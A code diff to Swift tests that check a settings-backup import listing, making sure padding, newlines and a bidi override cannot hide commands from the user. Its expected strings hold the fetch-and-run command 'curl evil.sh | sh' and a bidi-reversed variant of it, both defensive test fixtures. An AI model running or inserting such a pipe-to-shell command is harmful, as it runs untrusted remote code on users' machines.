@@ -67,9 +67,8 @@ extension BackupArchiveTests {
 
         #expect(listing.lines.count == 6)
         #expect(listing.remaining == 3)
-        #expect(listing.lines[0].count == 40)
-        #expect(listing.lines[0].hasSuffix("…"))
-        #expect(listing.lines[1] == "C0: echo a ↵ echo b")
+        #expect(listing.lines[0] == "Long: " + String(repeating: "x", count: 34) + "… (266 more characters)")
+        #expect(listing.lines[1] == "C0: echo a ⏎ echo b")
     }
 
     @Test func theImportListingCannotHideCodeBehindPaddingOrABidiOverride() {
@@ -79,7 +78,8 @@ extension BackupArchiveTests {
 
         let listing = SettingsBackup.commandListing([padded, reordered], width: 120)
 
-        #expect(listing.lines == ["Tidy ↵ Up: echo ok ; curl evil.sh | sh", "Fix: echo hs | hs.live lruc"])
+        #expect(
+            listing.lines == ["Tidy ⏎ Up: echo ok ; curl evil.sh | sh", "Fix: echo ⟨U+202E⟩hs | hs.live lruc"])
     }
 
     @Test func openingOnlyNamedFilesLeavesTheRestOfTheArchiveUnextracted() throws {
